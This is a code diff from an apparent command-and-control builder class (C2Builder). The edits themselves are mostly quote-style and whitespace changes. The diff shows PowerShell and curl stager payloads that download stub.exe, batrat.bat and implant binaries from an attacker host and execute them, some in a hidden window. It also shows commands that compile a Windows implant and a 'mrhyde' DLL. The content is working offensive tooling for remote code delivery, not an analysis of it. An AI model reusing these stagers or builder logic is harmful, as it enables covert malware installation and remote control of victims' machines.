@@ -652,11 +652,11 @@ class C2Builder:
 
         if choice == "1":
             payload = (
-                f"powershell -nop -c \"curl.exe -s --max-time 15 -o stub.exe "
+                f'powershell -nop -c "curl.exe -s --max-time 15 -o stub.exe '
                 f"{stage_proto}://{stage_host}:{stage_port}/s/stub.exe; "
                 f"if (!(Test-Path stub.exe) -or (Get-Item stub.exe -ErrorAction SilentlyContinue).Length -eq 0) {{ "
                 f"curl.exe -k -s --max-time 15 -o stub.exe {protocol}://{stage_host}:{lport}/s/stub.exe }}; "
-                f"if (Test-Path stub.exe) {{ Start-Process -FilePath (Resolve-Path .\\stub.exe).Path }}\""
+                f'if (Test-Path stub.exe) {{ Start-Process -FilePath (Resolve-Path .\\stub.exe).Path }}"'
             )
             print_msg(payload)
             self.onecmd(f"encodewinbase64 {payload}")
@@ -677,9 +677,9 @@ chmod +x /tmp/stub && \
             user_agent = user_agent_lin
         elif choice == "3":
             payload = (
-                f"powershell -nop -c \"curl.exe -k -s -o batrat.bat {stage_proto}://{lhost}:{stage_port}/s/batrat.bat; "
+                f'powershell -nop -c "curl.exe -k -s -o batrat.bat {stage_proto}://{lhost}:{stage_port}/s/batrat.bat; '
                 f"if (!(Test-Path batrat.bat)) {{ curl.exe -k -s -o batrat.bat {protocol}://{lhost}:{lport}/s/batrat.bat }}; "
-                f".\\batrat.bat\""
+                f'.\\batrat.bat"'
             )
             copy2clip(payload)
             user_agent = user_agent_win
@@ -918,11 +918,13 @@ chmod +x /tmp/stub && \
         elif platform == "windows":
             compile_cw = f"x86_64-w64-mingw32-gcc -o sessions/b{line}.exe sessions/wmr.c -lws2_32 -lwininet"
             command_mrhyde = f"x86_64-w64-mingw32-gcc -shared -o {path}/sessions/mrhyde.dll {path}/sessions/mrhydew.c -lkernel32 -luser32 -ladvapi32"
+
             def _win_fetch(name: str) -> str:
                 return (
                     f'Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -Command '
                     f'`"curl.exe -k -s -o {name} {stage_proto}://{lhost}:{stage_port}/s/{name} ; .\\{name}`""'
                 )
+
             print_msg(_win_fetch(implant_go))
             print_msg(_win_fetch(implant_go2))
             print_msg(_win_fetch(f"b{line}.exe"))
